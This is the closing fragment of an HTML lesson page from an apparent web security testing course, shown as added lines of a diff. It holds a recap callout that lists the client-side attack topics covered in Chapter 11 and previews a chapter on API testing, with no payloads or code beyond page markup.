+</div>
+
+<div class="callout mission" style="margin-top:1.5rem;">
+  <span class="label">🎉 Chapter 11 complete</span>
+  <p>That's all nine Client-side lessons. You can now trace a DOM source to a sink and prove XSS (11.1), escalate "harmless" HTML/CSS and redirects (11.2), steer the app's own requests with CSPT (11.3), read CORS misconfigurations (11.4), hijack clicks and tabs (11.5), test the three async channels (11.6), inventory browser storage and spot XSSI (11.7), pull off CSTI and DOM clobbering (11.8), and reason about XS-Leaks, service workers and DNS rebinding (11.9) — the whole browser-trust surface, grounded in the DOM as this chapter set out to be. Next up is <strong>Chapter 12 · API Testing</strong>: REST and GraphQL, mass assignment, and the server-side authz that client-side bugs so often pivot into. Want a short interleaved review of Chapter 11 first?</p>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
